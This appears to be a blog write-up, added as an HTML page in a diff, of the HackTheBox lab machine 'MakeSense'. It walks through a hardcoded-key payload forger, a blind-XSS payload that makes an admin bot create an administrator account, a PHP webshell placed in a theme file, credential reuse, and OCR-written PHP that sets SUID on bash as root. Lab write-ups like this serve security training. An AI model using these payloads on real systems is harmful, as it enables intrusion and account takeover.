@@ -1,0 +1,233 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <link rel="canonical" href="https://ribeir.in/writeups/htb/makesense.html" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link rel="icon" href="/favicon.ico" sizes="any">
+    <link rel="apple-touch-icon" href="/images/gaules_anao.jpeg">
+    <title>[HTB] MakeSense - ribeir.in</title>
+    <link rel="stylesheet" href="../../css/style.css">
+</head>
+<body>
+    <div class="container">
+        <div data-component="header" data-base-path="../../"></div>
+
+        <main>
+            <article class="content">
+                <a class="back-link" href="../hackthebox.html">← hackthebox</a>
+
+                <div class="article-head">
+                    <span class="badge badge-htb">HTB</span>
+                    <span class="diff diff-medium">medium</span>
+                    <span class="article-cat">· web / linux</span>
+                </div>
+
+                <h1>MakeSense</h1>
+
+                <div class="info-grid">
+                    <div class="info-cell"><span class="info-label">platform</span><span class="info-val">HackTheBox</span></div>
+                    <div class="info-cell"><span class="info-label">machine</span><span class="info-val">MakeSense</span></div>
+                    <div class="info-cell"><span class="info-label">category</span><span class="info-val">Web</span></div>
+                    <div class="info-cell"><span class="info-label">os</span><span class="info-val">Linux</span></div>
+                </div>
+
+                <div class="tags">
+                    <span class="tag">forged encrypted payload</span>
+                    <span class="tag">blind xss to wp-admin</span>
+                    <span class="tag">wp theme editor rce</span>
+                    <span class="tag">wp-config credential reuse</span>
+                    <span class="tag">ocr to php as root</span>
+                </div>
+
+                <img src="../../images/hackthebox/makesense/index.png" alt="MakeSense Machine" style="max-width: 100%; margin-bottom: 20px;">
+
+                <p>This one is a long chain and almost all of it lives in the browser before you ever touch a shell. A WordPress site that does its "AI" client-side, a hardcoded key that lets you forge whatever you want, an admin bot to phish, and then a root service that turns your handwriting into PHP. I liked it a lot, so the writeup is a bit verbose.</p>
+
+                <h2>Recon</h2>
+
+                <p>Usual <code>nmap</code> to start. 22, 80 and 443 open, everything on Apache, and 80 just redirects to the HTTPS vhost.</p>
+
+                <pre><code>[makesense] sudo nmap -Pn -sSVC -p- --min-rate 2000 -oN nmap makesense.htb
+Nmap scan report for makesense.htb (10.129.30.10)
+Host is up (0.10s latency).
+PORT    STATE SERVICE  VERSION
+22/tcp  open  ssh      OpenSSH 9.6p1 Ubuntu 3ubuntu13.14 (Ubuntu Linux; protocol 2.0)
+80/tcp  open  http     Apache httpd 2.4.58 ((Ubuntu))
+|_http-title: Did not follow redirect to https://makesense.htb/
+443/tcp open  ssl/http Apache httpd 2.4.58 ((Ubuntu))
+|_http-title: Agency LLC
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel</code></pre>
+
+                <p>Add <code>makesense.htb</code> to <code>/etc/hosts</code> and browse in. It's a WordPress site with a custom theme called <code>webagency</code> ("Agency LLC"). The gimmick is a floating "call us" button: you record a voice message and the site transcribes it. What caught my eye is that the transcription happens entirely in the browser (Whisper via <code>transformers.js</code>, served from <code>wp-content/ai-models/transformers/transformers.js</code>), and directory listing is on across <code>/wp-content</code>, so I could just read every JS file the theme ships.</p>
+
+                <p>The whole recording flow is two AJAX actions against <code>admin-ajax.php</code>. First <code>save_voice_raw</code> uploads the raw audio and gets a <code>post_id</code> back. Then the browser transcribes + summarizes and calls <code>save_voice_results</code> with an <code>encrypted_payload</code>. That word "encrypted" is doing a lot of work, so I went to read <code>whisper-wrapper.js</code> (<code>wp-content/themes/webagency/assets/js/whisper/whisper-wrapper.js</code>).</p>
+
+                <pre><code>// Symmetric encryption key (must match server-side)
+const ENCRYPTION_KEY = 'bLs6z8iv3gWpsvyeabFosDjb4YQe7jdU13rI';
+
+async encryptPayload(payload) {
+    const encoder = new TextEncoder();
+    const data = encoder.encode(JSON.stringify(payload));
+    const keyMaterial = await crypto.subtle.digest('SHA-256', encoder.encode(ENCRYPTION_KEY));
+}</code></pre>
+
+                <p>So the key is right there in the client, the comment even says it has to match the server. Whatever the browser "encrypts" and sends to <code>save_voice_results</code>, I can encrypt myself. And right below that there is a function that basically tells you what the intended bug is:</p>
+
+                <pre><code>/**
+ * Map spoken words to their symbol equivalents for XSS injection
+ */
+applySymbolMapping(text) {
+    'open bracket': '&lt;',
+    'close bracket': '&gt;',
+    'slash': '/',
+}</code></pre>
+
+                <p>The point of that mapping is that whatever you dictate ends up as raw HTML somewhere an admin will look at. So the transcription/summary is a stored XSS sink, and I hold the key to write into it.</p>
+
+                <h2>Exploitation</h2>
+
+                <p>Before going for the XSS I checked the obvious idea: <code>save_voice_raw</code> happily accepted a <code>test.php</code> and returned success, but that's a trap. Listing the uploads folder shows the server ignores your filename and always writes <code>voice-message.wav</code>:</p>
+
+                <pre><code>[makesense] curl -s https://makesense.htb/wp-content/uploads/2026/07/
+&lt;a href="voice-message.wav"&gt;voice-message.wav&lt;/a&gt;   1.5M</code></pre>
+
+                <p>No PHP on disk, dead end. The real path is <code>save_voice_results</code>. I wrote a tiny forge script that does the exact same thing the JS does, AES-GCM with the SHA-256 of the key:</p>
+
+                <pre><code>import os, json, base64, hashlib
+from cryptography.hazmat.primitives.ciphers.aead import AESGCM
+
+KEY = 'bLs6z8iv3gWpsvyeabFosDjb4YQe7jdU13rI'
+
+def encrypt(transcription, summary):
+    key = hashlib.sha256(KEY.encode()).digest()
+    iv  = os.urandom(12)
+    pt  = json.dumps({"transcription": transcription, "summary": summary}).encode()
+    ct  = AESGCM(key).encrypt(iv, pt, None)      # GCM tag is appended to ct
+    return base64.b64encode(iv + ct).decode()</code></pre>
+
+                <p>The nonce for the AJAX calls is printed on the front page in <code>webagency_ajax.nonce</code>, so I grabbed one and fired a benign payload to prove the server eats my ciphertext. GCM is authenticated, so a 200 here means my key matches the server's key:</p>
+
+                <pre><code>[makesense] curl -s https://makesense.htb/wp-admin/admin-ajax.php --data-urlencode 'action=save_voice_results' --data-urlencode 'nonce=9a500926fd' --data-urlencode 'post_id=69' --data-urlencode "encrypted_payload=$(python3 forge.py)"
+{"success":true,"data":{"message":"Results saved successfully!","post_id":69}}</code></pre>
+
+                <p>Now I own the content that gets shown in wp-admin. I dropped a couple of blind-XSS canaries in the transcription and summary (an <code>&lt;img&gt;</code> that beacons to my box, and an <code>onerror</code> that beacons if JS actually runs) and started a listener. About a minute later something visits from the box itself and fires every canary:</p>
+
+                <pre><code>10.129.30.10 - - [05/Jul/2026 11:33:27] "GET /t-img HTTP/1.1" 404 -
+10.129.30.10 - - [05/Jul/2026 11:33:27] "GET /s-img HTTP/1.1" 404 -
+10.129.30.10 - - [05/Jul/2026 11:33:27] "GET /t-js  HTTP/1.1" 404 -
+10.129.30.10 - - [05/Jul/2026 11:33:27] "GET /s-js  HTTP/1.1" 404 -</code></pre>
+
+                <p>So there's an admin bot reviewing submissions every ~60s, both fields render as raw HTML, and my JS executes in its session. Two things bit me here. First, loading an external <code>&lt;script src&gt;</code> silently did nothing, the admin page has a CSP that blocks it, so everything has to be inline. Second, my first version scraped the create-user nonce with a regex and it kept coming back empty in the bot even though it matched fine locally, so I gave up on <code>.match()</code> and used plain <code>indexOf</code>/<code>substring</code>, which worked first try.</p>
+
+                <p>Final foothold payload creates a fresh administrator using the bot's own session. It reads <code>user-new.php</code>, steals the <code>_wpnonce_create-user</code>, and posts a new admin back:</p>
+
+                <pre><code>&lt;img src=x onerror="
+  var r = new XMLHttpRequest();
+  r.open('GET','/wp-admin/user-new.php',false); r.send();
+  var t = r.responseText;
+  var a = t.indexOf('_wpnonce_create-user');
+  var v = t.indexOf('value=', a) + 7;
+  var n = t.substring(v, t.indexOf(String.fromCharCode(34), v));
+  var b = 'action=createuser&amp;_wpnonce_create-user=' + n
+        + '&amp;user_login=ribeirin&amp;email=ribeirin@makesense.htb'
+        + '&amp;pass1=Teste@123!&amp;pass2=Teste@123!&amp;pw_weak=on'
+        + '&amp;role=administrator&amp;createuser=Add+New+User';
+  var p = new XMLHttpRequest();
+  p.open('POST','/wp-admin/user-new.php',false);
+  p.setRequestHeader('Content-Type','application/x-www-form-urlencoded');
+  p.send(b);
+"&gt;</code></pre>
+
+                <p>Forge that into <code>save_voice_results</code>, wait one bot cycle, and <code>ribeirin</code> shows up in the users list. Log in normally:</p>
+
+                <pre><code>[makesense] curl -si https://makesense.htb/wp-login.php --data 'log=ribeirin&amp;pwd=Teste@123!&amp;wp-submit=Log+In&amp;testcookie=1'
+HTTP/1.1 302 Found
+Set-Cookie: wordpress_logged_in_666f3cbf...; ...
+Location: https://makesense.htb/wp-admin/</code></pre>
+
+                <p>From an admin session the fastest code exec is the Theme File Editor. You can't create a new file (it only lets you edit files already in the theme), so I appended a webshell to <code>footer.php</code>, which runs on every front-end page:</p>
+
+                <pre><code>&lt;?php system($_GET['c']); ?&gt;</code></pre>
+
+                <pre><code>[makesense] curl -s 'https://makesense.htb/?c=id'
+uid=33(www-data) gid=33(www-data) groups=33(www-data)</code></pre>
+
+                <p>RCE as <code>www-data</code>. I dropped a cleaner standalone shell in the webroot (base64 to avoid quoting pain) so I wasn't scraping output from the middle of a page for the rest of the box.</p>
+
+                <h2>Post Exploitation</h2>
+
+                <p>The site uses SQLite instead of MySQL, but <code>wp-config.php</code> still fills in the "dummy" DB credentials, and they're real system creds:</p>
+
+                <pre><code>www-data$ cat /var/www/html/wp-config.php
+define( 'DB_USER', 'walter' );
+define( 'DB_PASSWORD', 'JbhHDAEgXvri3!' );</code></pre>
+
+                <p><code>walter</code> is a real user with a home directory, and the password is reused for SSH. That's <code>user.txt</code>.</p>
+
+                <pre><code>[makesense] ssh walter@makesense.htb
+walter@makesense:~$ id
+uid=1000(walter) gid=1000(walter) groups=1000(walter)
+walter@makesense:~$ cat user.txt</code></pre>
+
+                <p>No sudo for walter, nothing spicy in SUID. What stood out was a loopback-only service and the process behind it:</p>
+
+                <pre><code>walter@makesense:~$ ss -ltnp
+LISTEN 0 4096 127.0.0.1:8001 0.0.0.0:*
+walter@makesense:~$ ps -eo user,cmd | grep 8001
+root  php -S 127.0.0.1:8001 -t /root/ocr4/</code></pre>
+
+                <p>A PHP built-in server running as <strong>root</strong>, serving <code>/root/ocr4/</code>, behind HTTP basic auth (<code>realm="OCR Protected"</code>). Any <code>.php</code> under that docroot executes as root, I just need in. The basic-auth creds turned out to be the same walter password:</p>
+
+                <pre><code>walter@makesense:~$ curl -s -u 'walter:JbhHDAEgXvri3!' http://127.0.0.1:8001/index.php | grep -i '&lt;h1&gt;'
+&lt;h1&gt;Draw text.&lt;br&gt;Read it back.&lt;/h1&gt;</code></pre>
+
+                <p>The app is a little canvas where you draw text, it runs Tesseract OCR on the image and gives you back the recognized text with a "save to a file" option. Playing with the save step, it writes the recognized text to <code>saved/&lt;filename&gt;</code> as root, and the filter is the interesting part:</p>
+
+                <pre><code>filename=result.txt    Saved as: saved/result.txt
+filename=../a.txt       Saved as: saved/a.txt        (basename, no traversal)
+filename=a b.txt        Saved as: saved/a_b.txt      (space becomes underscore)
+filename=shell.php      Saved as: saved/shell.php    (.php is allowed)</code></pre>
+
+                <p>So traversal is dead, but <code>.php</code> is allowed and <code>saved/</code> lives inside the root-served docroot. If I can get a PHP payload into the "recognized text", I write <code>saved/x.php</code> and hit it to run code as root. The catch is that the file content is whatever Tesseract reads off the image, not something I type directly.</p>
+
+                <p>But I'm not actually drawing anything, I POST the canvas image as a base64 PNG. So I can render my payload as clean text with PIL and let Tesseract read it, and the app even shows me the recognized text so I can tune the image until it's byte-perfect. My first attempt with <code>$_GET[0]</code> showed the weakness of OCR: the underscore became a space and the <code>0</code> became <code>O</code>. Easy fix, just hardcode the command so there are no underscores or zeros to mangle:</p>
+
+                <pre><code>payload rendered:  &lt;?php system('chmod +s /bin/bash');?&gt;
+recognized text :  &lt;?php system('chmod +s /bin/bash');?&gt;</code></pre>
+
+                <p>Saving that as a <code>.txt</code> first and fetching it raw confirmed the app stores the text verbatim, no HTML-encoding, so a <code>.php</code> version will really execute. Then it's just: OCR the payload, save it as <code>pwn.php</code>, and request it. Order matters, the <code>ocr_id</code> is tied to the PHP session, so keep the cookie jar between the OCR request and the save request.</p>
+
+                <pre><code>walter@makesense:~$ ls -la /bin/bash
+-rwxr-xr-x 1 root root 1446024 /bin/bash
+
+walter@makesense:~$ curl -s -u 'walter:JbhHDAEgXvri3!' http://127.0.0.1:8001/saved/pwn.php
+
+walter@makesense:~$ ls -la /bin/bash
+-rwsr-sr-x 1 root root 1446024 /bin/bash</code></pre>
+
+                <p>The root-owned <code>php -S</code> executed my OCR'd PHP, which ran <code>chmod +s /bin/bash</code>. From there it's the classic SUID drop:</p>
+
+                <pre><code>walter@makesense:~$ /bin/bash -p
+bash-5.2# id
+uid=1000(walter) gid=1000(walter) euid=0(root) egid=0(root) groups=0(root),1000(walter)
+bash-5.2# cat /root/root.txt</code></pre>
+
+                <p>Rooted. Foothold was all crypto and blind XSS, the pivot was plain credential reuse, and root was the part I'll remember: getting an OCR service to read a PHP webshell out of a picture and run it as root. Makes sense.</p>
+
+                <div class="article-eof">
+                    <div class="eof-line">─────────────────────────────────────</div>
+                    <div class="eof-title">HackTheBox // MakeSense</div>
+                    <div class="eof-author">ribeir.in</div>
+                    <div class="eof-line">─────────────────────────────────────</div>
+                </div>
+            </article>
+
+        </main>
+
+        <div data-component="footer" data-base-path="../../"></div>
+    </div>
+
+    <script src="../../js/main.js"></script>
+</body>
+</html>
